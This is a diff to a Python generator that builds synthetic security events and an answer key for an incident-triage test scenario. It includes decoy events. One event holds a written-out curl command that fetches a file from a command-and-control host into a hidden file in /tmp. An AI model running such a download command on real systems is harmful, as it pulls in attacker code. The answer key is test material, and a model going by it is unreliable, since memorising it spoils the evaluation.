@@ -874,6 +874,70 @@ def expected_flows(g, resources, records):
     }
 
 
+# Security events (openspec/changes/secops-events): the events Google SecOps would keep, in its UDM format, never
+# loaded into the stores; context/events.py reads them from events.json. Before the alert, a process of the exposed
+# api-checkout calls the C2 destination; ana.exemplo logs in from an address she never used and reads the receipts
+# bucket. Traps: api-checkout two days before, api-antifraude in the same window, and the api-checkout of the dev
+# account (same name, another ID) at the same time.
+EVENTS_WINDOW = ("2026-11-20T01:00:00Z", "2026-11-20T03:42:00Z")  # 2 hours before the alert, 30 minutes after
+USUAL_IP, NEW_IP = "198.51.100.20", "192.0.2.77"
+
+
+def security_events(scopes, resources):
+    account = scopes["pagamentos-prod"]["ref"]
+    ana = f"arn:aws:iam::{account}:user/ana.exemplo"
+    bucket = resources[("pagamentos-prod", "comprovantes-pagamentos")]
+
+    def host(resource, ip=None):
+        return {"hostname": resource.rsplit("/", 1)[1], "asset_id": resource, **({"ip": [ip]} if ip else {})}
+
+    def user(arn, ip):
+        return {"user": {"userid": arn, "user_display_name": arn.rsplit("/", 1)[1]}, "ip": [ip]}
+
+    def event(n, type_, at, product, principal, target, **extra):
+        return {"metadata": {"id": f"EVT-SYNT-{n:04d}", "event_type": type_, "event_timestamp": at,
+                             "product_name": product, "synthetic": True},
+                "principal": principal, "target": target, **extra}
+
+    checkout = resources[("pagamentos-prod", "api-checkout")]
+    curl = {"command_line": f"curl -s https://{C2_DESTINATION}/k -o /tmp/.k", "file": {"full_path": "/usr/bin/curl"}}
+    return [
+        event(1, "PROCESS_LAUNCH", "2026-11-20T03:04:30Z", "Runtime de container", host(checkout, SCENARIO_IP),
+              {"ip": [C2_DESTINATION]}, process=curl),
+        event(2, "NETWORK_CONNECTION", "2026-11-20T03:05:00Z", "Runtime de container", host(checkout, SCENARIO_IP),
+              {"ip": [C2_DESTINATION], "port": 443}, network={"ip_protocol": "TCP", "direction": "OUTBOUND"}),
+        event(3, "USER_LOGIN", "2026-11-20T01:40:00Z", "AWS Console", user(ana, USUAL_IP), {"application": "aws"},
+              security_result=[{"action": ["ALLOW"]}]),
+        event(4, "USER_LOGIN", "2026-11-20T02:58:00Z", "AWS Console", user(ana, NEW_IP), {"application": "aws"},
+              security_result=[{"action": ["ALLOW"], "summary": "primeiro login deste endereço"}]),
+        event(5, "USER_RESOURCE_ACCESS", "2026-11-20T03:01:00Z", "AWS Console", user(ana, NEW_IP),
+              {"resource": {"name": bucket.rsplit(":", 1)[1], "product_object_id": bucket}},
+              security_result=[{"action": ["ALLOW"]}]),
+        event(6, "PROCESS_LAUNCH", "2026-11-18T03:05:00Z", "Runtime de container", host(checkout, SCENARIO_IP),
+              {"ip": ["10.20.9.9"]}, process={"command_line": "/app/healthcheck"}),
+        event(7, "PROCESS_LAUNCH", "2026-11-20T03:06:00Z", "Runtime de container",
+              host(resources[("pagamentos-prod", "api-antifraude")]), {}, process={"command_line": "/app/score"}),
+        event(8, "PROCESS_LAUNCH", "2026-11-20T03:05:00Z", "Runtime de container",
+              host(resources[("pagamentos-dev", "api-checkout")]), {}, process={"command_line": "/app/migrate"}),
+    ]
+
+
+def expected_events(scopes, resources, events):
+    """The events each entity has in the window of the alert, from the generator's plan, and the traps."""
+    in_window = lambda e: EVENTS_WINDOW[0] <= e["metadata"]["event_timestamp"] <= EVENTS_WINDOW[1]
+    ana = f"arn:aws:iam::{scopes['pagamentos-prod']['ref']}:user/ana.exemplo"
+    checkout = resources[("pagamentos-prod", "api-checkout")]
+    of = lambda test: [e["metadata"]["id"] for e in sorted(events, key=lambda e: e["metadata"]["event_timestamp"])
+                       if in_window(e) and test(e)]
+    return {"window": list(EVENTS_WINDOW),
+            "resource": {"id": checkout, "ids": of(lambda e: e["principal"].get("asset_id") == checkout),
+                         "process": "EVT-SYNT-0001"},
+            "identity": {"id": ana, "credential": "AKIASYNTEXEMPLO00001",
+                         "ids": of(lambda e: (e["principal"].get("user") or {}).get("userid") == ana),
+                         "new_ip": NEW_IP, "new_ip_event": "EVT-SYNT-0004"},
+            "traps": ["EVT-SYNT-0006", "EVT-SYNT-0007", "EVT-SYNT-0008"]}
+
+
 # Data access logs (openspec/changes/data-access-logs): S3 data events from CloudTrail and the audit of the
 # RDS database, only in Elasticsearch. In the night of the alert, api-checkout-role (the exposed workload)
 # reads many objects of the card receipts bucket and worker-conciliacao-role deletes objects and rows. A
@@ -1263,6 +1327,8 @@ def generate(dest):
     answer_key["data_access"] = expected_data_access(scopes, resources, raw)
     raw.update(management_records(scopes, resources))
     answer_key["api_calls"] = expected_api_calls(raw)
+    events = security_events(scopes, resources)
+    answer_key["events"] = expected_events(scopes, resources, events)
     answer_key["crown_jewel_suggestions"] = expected_crown_jewel_suggestions(
         g, resources, risks, answer_key["data_access"]["accesses"])
     # The identity triage brings the calls of the identity in the day before the alert, as the techniques do.
@@ -1286,6 +1352,7 @@ def generate(dest):
     for source, docs in raw.items():
         write(f"raw/{source}.json", docs)
     write("discovery_answer_key.json", discovery_answer_key())
+    write("events.json", events)  # read by context/events.py; never loaded into the stores
     write("incidents.json", incidents)
     write("risks.json", risks)
     write("scenario.json", answer_key)
